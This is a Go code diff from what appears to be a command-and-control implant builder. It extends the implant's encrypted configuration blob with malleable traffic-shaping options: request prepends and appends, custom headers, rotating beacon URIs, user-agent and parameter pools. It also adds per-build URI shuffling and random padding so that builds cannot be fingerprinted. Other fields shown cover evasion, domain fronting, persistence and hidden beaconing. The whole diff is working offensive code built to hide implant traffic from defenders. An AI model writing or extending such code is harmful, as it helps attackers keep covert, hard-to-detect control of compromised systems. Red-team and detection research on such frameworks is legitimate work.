@@ -59,6 +59,12 @@ type agentConfigJSON struct {
 	MTLSCA           string `json:"mtls_ca"`
 	PinnedCertSHA256 string `json:"pinned_cert"`
 	SelfCheckSHA256  string `json:"self_check"`
+	MalleablePrepend string `json:"malleable_prepend"`
+	MalleableAppend  string `json:"malleable_append"`
+	// Request-side transforms (applied by the agent to outbound beacons).
+	MalleableRequestPrepend string            `json:"malleable_request_prepend"`
+	MalleableRequestAppend  string            `json:"malleable_request_append"`
+	MalleableRequestHeaders map[string]string `json:"malleable_request_headers"`
 	// Max random bytes appended to the HTTP/WS beacon body (0=disabled).
 	ContentLengthJitter string `json:"content_length_jitter"`
 	// Startup delay window in seconds (0/0 = disabled).
@@ -68,6 +74,17 @@ type agentConfigJSON struct {
 	BeaconRandomization string `json:"beacon_randomization"`
 	// Max random delay in milliseconds added per beacon (0 = no cap)
 	MaxRandomIntervalMs string `json:"max_random_interval_ms"`
+	// v2 chains + rotation (agent parses ServerOutput via MalleableRespDecode).
+	MalleableRespDecode string `json:"malleable_resp_decode"`
+	MalleableClientID   string `json:"malleable_client_id"`
+	MalleableClientMeta string `json:"malleable_client_meta"`
+	BeaconURIs          string `json:"beacon_uris"`
+	Parameter           string `json:"parameter"`
+	MalleablePlacement  string `json:"malleable_placement"`
+	UserAgents          string `json:"user_agents"`
+	JitterURI           string `json:"jitter_uri"`
+	ParameterNames      string `json:"parameter_names"`
+	RequestHeaderPool   string `json:"request_header_pool"`
 	// Pad is per-build random hex filler so the blob length varies per build
 	// even for identical configs. The agent ignores unknown fields.
 	Pad string `json:"pad,omitempty"`
@@ -139,7 +156,7 @@ func obfuscateBlobKeyed(plaintext, key []byte) string {
 
 // buildConfigBlobKeyed serializes the resolved implant configuration into the
 // obfuscated runtime config block that the agent decodes during init().
-func marshalConfigBlobJSON(cfg ImplantConfig) []byte {
+func marshalConfigBlobJSON(cfg ImplantConfig, profile MalleableProfile) []byte {
 	mtlsCertB64, mtlsKeyB64, mtlsCAB64 := mtlsBlobValues(cfg)
 	chameleon, chameleonProfile := cfg.tlsFingerprintBlobValues()
 	// Bootstrap-only compile: embed only what the agent needs to reach the
@@ -156,11 +173,14 @@ func marshalConfigBlobJSON(cfg ImplantConfig) []byte {
 			transport = "http"
 		}
 		bc := agentConfigJSON{
-			C2URL:           cfg.C2URL,
-			Protocol:        cfg.Protocol,
-			BeaconTransport: transport,
-			RegSecretID:     cfg.RegSecretID,
-			RegSecret:       cfg.RegSecret,
+			C2URL:                   cfg.C2URL,
+			Protocol:                cfg.Protocol,
+			BeaconTransport:         transport,
+			RegSecretID:             cfg.RegSecretID,
+			RegSecret:               cfg.RegSecret,
+			MalleableRequestPrepend: cfg.MalleableRequestPrepend,
+			MalleableRequestAppend:  cfg.MalleableRequestAppend,
+			MalleableRequestHeaders: cfg.MalleableRequestHeaders,
 			// Beacon timing randomization must be baked even for bootstrap
 			// builds: unlike interval/jitter it has NO over-the-wire slot.
 			// NetworkConfig carries interval/jitter (so they are not burned in),
@@ -228,57 +248,72 @@ func marshalConfigBlobJSON(cfg ImplantConfig) []byte {
 	}
 
 	bc := agentConfigJSON{
-		C2URL:               cfg.C2URL,
-		Interval:            fmt.Sprintf("%d", cfg.Interval),
-		Jitter:              fmt.Sprintf("%d", cfg.Jitter),
-		UserAgent:           cfg.UserAgent,
-		Persist:             persistStr,
-		SkipTLSVerify:       skipTLSTxt,
-		Protocol:            cfg.Protocol,
-		Debug:               fmt.Sprintf("%t", cfg.Debug),
-		BeaconURI:           cfg.BeaconURI,
-		BeaconMethod:        cfg.Method,
-		ListenerID:          listenerID,
-		P2PMode:             p2pMode,
-		P2PParent:           cfg.P2PParent,
-		P2PListenAddr:       cfg.P2PListenAddr,
-		DNSDomain:           cfg.DNSDomain,
-		DNSServer:           cfg.DNSServer,
-		DNSDoHURL:           cfg.DNSDoHURL,
-		DNSDoTAddr:          cfg.DNSDoTAddr,
-		DNSObscure:          fmt.Sprintf("%t", cfg.DNSObscure),
-		Proxy:               cfg.Proxy,
-		CryptoKey:           cfg.CryptoKey,
-		BeaconKey:           cfg.BeaconKey,
-		RegSecretID:         cfg.RegSecretID,
-		RegSecret:           cfg.RegSecret,
-		ExpiryDate:          cfg.ExpiryDate,
-		Evasion:             evasionStr,
-		GhostMode:           ghostModeStr,
-		C2Resolver:          cfg.C2Resolver,
-		DomainFront:         cfg.DomainFront,
-		WorkingStart:        cfg.WorkingStart,
-		WorkingEnd:          cfg.WorkingEnd,
-		WorkingTZ:           cfg.WorkingTZ,
-		BeaconTransport:     transport,
-		SSHUser:             cfg.SSHUser,
-		SSHPassword:         cfg.SSHPassword,
-		SSHKey:              cfg.SSHKey,
-		SSHHostKey:          cfg.SSHHostKey,
-		MTLSCert:            mtlsCertB64,
-		MTLSKey:             mtlsKeyB64,
-		MTLSCA:              mtlsCAB64,
-		PinnedCertSHA256:    cfg.PinnedCertSHA256,
-		SelfCheckSHA256:     cfg.SelfCheckSHA256,
-		ContentLengthJitter: fmt.Sprintf("%d", cfg.ContentLengthJitter),
-		StartDelayMin:       fmt.Sprintf("%d", cfg.StartDelayMin),
-		StartDelayMax:       fmt.Sprintf("%d", cfg.StartDelayMax),
-		BeaconRandomization: cfg.BeaconRandomization,
-		MaxRandomIntervalMs: fmt.Sprintf("%d", cfg.MaxRandomIntervalMs),
-		Chameleon:           chameleon,
-		ChameleonProfile:    chameleonProfile,
-		BuildVersion:        cfg.BuildVersion,
-		ModuleHostWatchDir:  cfg.ModuleHostWatchDir,
+		C2URL:                   cfg.C2URL,
+		Interval:                fmt.Sprintf("%d", cfg.Interval),
+		Jitter:                  fmt.Sprintf("%d", cfg.Jitter),
+		UserAgent:               cfg.UserAgent,
+		Persist:                 persistStr,
+		SkipTLSVerify:           skipTLSTxt,
+		Protocol:                cfg.Protocol,
+		Debug:                   fmt.Sprintf("%t", cfg.Debug),
+		BeaconURI:               cfg.BeaconURI,
+		BeaconMethod:            cfg.Method,
+		ListenerID:              listenerID,
+		P2PMode:                 p2pMode,
+		P2PParent:               cfg.P2PParent,
+		P2PListenAddr:           cfg.P2PListenAddr,
+		DNSDomain:               cfg.DNSDomain,
+		DNSServer:               cfg.DNSServer,
+		DNSDoHURL:               cfg.DNSDoHURL,
+		DNSDoTAddr:              cfg.DNSDoTAddr,
+		DNSObscure:              fmt.Sprintf("%t", cfg.DNSObscure),
+		Proxy:                   cfg.Proxy,
+		CryptoKey:               cfg.CryptoKey,
+		BeaconKey:               cfg.BeaconKey,
+		RegSecretID:             cfg.RegSecretID,
+		RegSecret:               cfg.RegSecret,
+		ExpiryDate:              cfg.ExpiryDate,
+		Evasion:                 evasionStr,
+		GhostMode:               ghostModeStr,
+		C2Resolver:              cfg.C2Resolver,
+		DomainFront:             cfg.DomainFront,
+		WorkingStart:            cfg.WorkingStart,
+		WorkingEnd:              cfg.WorkingEnd,
+		WorkingTZ:               cfg.WorkingTZ,
+		BeaconTransport:         transport,
+		SSHUser:                 cfg.SSHUser,
+		SSHPassword:             cfg.SSHPassword,
+		SSHKey:                  cfg.SSHKey,
+		SSHHostKey:              cfg.SSHHostKey,
+		MTLSCert:                mtlsCertB64,
+		MTLSKey:                 mtlsKeyB64,
+		MTLSCA:                  mtlsCAB64,
+		PinnedCertSHA256:        cfg.PinnedCertSHA256,
+		SelfCheckSHA256:         cfg.SelfCheckSHA256,
+		MalleablePrepend:        cfg.MalleablePrepend,
+		MalleableAppend:         cfg.MalleableAppend,
+		MalleableRequestPrepend: cfg.MalleableRequestPrepend,
+		MalleableRequestAppend:  cfg.MalleableRequestAppend,
+		MalleableRequestHeaders: cfg.MalleableRequestHeaders,
+		ContentLengthJitter:     fmt.Sprintf("%d", cfg.ContentLengthJitter),
+		StartDelayMin:           fmt.Sprintf("%d", cfg.StartDelayMin),
+		StartDelayMax:           fmt.Sprintf("%d", cfg.StartDelayMax),
+		BeaconRandomization:     cfg.BeaconRandomization,
+		MaxRandomIntervalMs:     fmt.Sprintf("%d", cfg.MaxRandomIntervalMs),
+		MalleableRespDecode:     cfg.MalleableServerOutput,
+		MalleableClientID:       cfg.MalleableClientID,
+		MalleableClientMeta:     cfg.MalleableClientMetadata,
+		BeaconURIs:              strings.Join(cfg.BeaconURIs, ","),
+		Parameter:               cfg.Parameter,
+		MalleablePlacement:      cfg.Placements,
+		UserAgents:              strings.Join(cfg.UserAgents, "\n"),
+		JitterURI:               map[bool]string{true: "true", false: "false"}[cfg.JitterURI],
+		ParameterNames:          strings.Join(cfg.ParameterNames, "\n"),
+		RequestHeaderPool:       strings.Join(cfg.RequestHeaderPool, "\n"),
+		Chameleon:               chameleon,
+		ChameleonProfile:        chameleonProfile,
+		BuildVersion:            cfg.BuildVersion,
+		ModuleHostWatchDir:      cfg.ModuleHostWatchDir,
 	}
 	raw, err := json.Marshal(bc)
 	if err != nil {
@@ -296,18 +331,38 @@ func randomPadHex(n int) string {
 	return hex.EncodeToString(b)
 }
 
+// shuffleBeaconURIs returns a per-build random ordering of the beacon URI pool
+// so the serialized blob order is not a stable fingerprint.
+func shuffleBeaconURIs(in []string) []string {
+	out := append([]string(nil), in...)
+	for i := len(out) - 1; i > 0; i-- {
+		var j int
+		buf := make([]byte, 8)
+		if _, err := rand.Read(buf); err != nil {
+			break
+		}
+		v := uint64(buf[0]) | uint64(buf[1])<<8 | uint64(buf[2])<<16 | uint64(buf[3])<<24 |
+			uint64(buf[4])<<32 | uint64(buf[5])<<40 | uint64(buf[6])<<48 | uint64(buf[7])<<56
+		j = int(v % uint64(i+1))
+		out[i], out[j] = out[j], out[i]
+	}
+	return out
+}
+
 // buildConfigBlobKeyed produces the obfuscated config blob and the strxor-encoded
 // per-build AES key to inject via -X main.SConfigKey. Each build gets a unique
 // key, so a captured blob from one implant cannot be decrypted with another
 // implant's key (eliminating the fleet-wide shared constant).
-func buildConfigBlobKeyed(cfg ImplantConfig) (blob string, sConfigKey string) {
+func buildConfigBlobKeyed(cfg ImplantConfig, profile MalleableProfile) (blob string, sConfigKey string) {
 	// Per-build jitter: random pad length 8-40 bytes + shuffled URI order so
 	// identical configs still produce different-length blobs.
 	padLen := 8
 	if b := make([]byte, 1); func() bool { _, err := rand.Read(b); return err == nil }() {
 		padLen = 8 + int(b[0]%33) // 8-40
 	}
-	raw := marshalConfigBlobJSONWithPad(cfg, randomPadHex(padLen))
+	cfgCopy := cfg
+	cfgCopy.BeaconURIs = shuffleBeaconURIs(cfg.BeaconURIs)
+	raw := marshalConfigBlobJSONWithPad(cfgCopy, profile, randomPadHex(padLen))
 	if raw == nil {
 		return "", ""
 	}
@@ -319,8 +374,8 @@ func buildConfigBlobKeyed(cfg ImplantConfig) (blob string, sConfigKey string) {
 }
 
 // marshalConfigBlobJSONWithPad is marshalConfigBlobJSON plus a random pad field.
-func marshalConfigBlobJSONWithPad(cfg ImplantConfig, pad string) []byte {
-	raw := marshalConfigBlobJSON(cfg)
+func marshalConfigBlobJSONWithPad(cfg ImplantConfig, profile MalleableProfile, pad string) []byte {
+	raw := marshalConfigBlobJSON(cfg, profile)
 	if raw == nil {
 		return nil
 	}
